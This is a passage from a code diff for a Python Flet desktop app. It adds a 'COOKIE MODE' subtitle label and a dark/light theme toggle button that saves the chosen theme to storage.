+                                    "COOKIE MODE • v7.5" if is_cookie else APP_SUBTITLE.upper(),
                                     size=10,
                                     weight=ft.FontWeight.BOLD,
                                     color="#14B8A6" if is_cookie else th["accent"],
@@ -5593,6 +5957,17 @@ def main(page: ft.Page):
                             padding=ft.padding.symmetric(horizontal=10, vertical=5),
                             border_radius=999,
                             content=ft.Text(active_name or ("Cookie" if is_cookie else "Guest"), size=11, weight=ft.FontWeight.BOLD, color=pill_fg),
+                        ),
+                        ft.IconButton(
+                            icon=ICONS.LIGHT_MODE if theme_state["name"] == "dark" else ICONS.DARK_MODE,
+                            icon_color=th["text_primary"],
+                            icon_size=19,
+                            tooltip="Toggle Dark/Light Theme",
+                            on_click=lambda _: (
+                                theme_state.__setitem__("name", "light" if theme_state["name"] == "dark" else "dark"),
+                                storage_set(STORAGE_KEY_THEME, theme_state["name"]),
+                                apply_theme_global(),
+                            ),
                         ),
                         ft.IconButton(
                             icon=ICONS.INFO_OUTLINE,
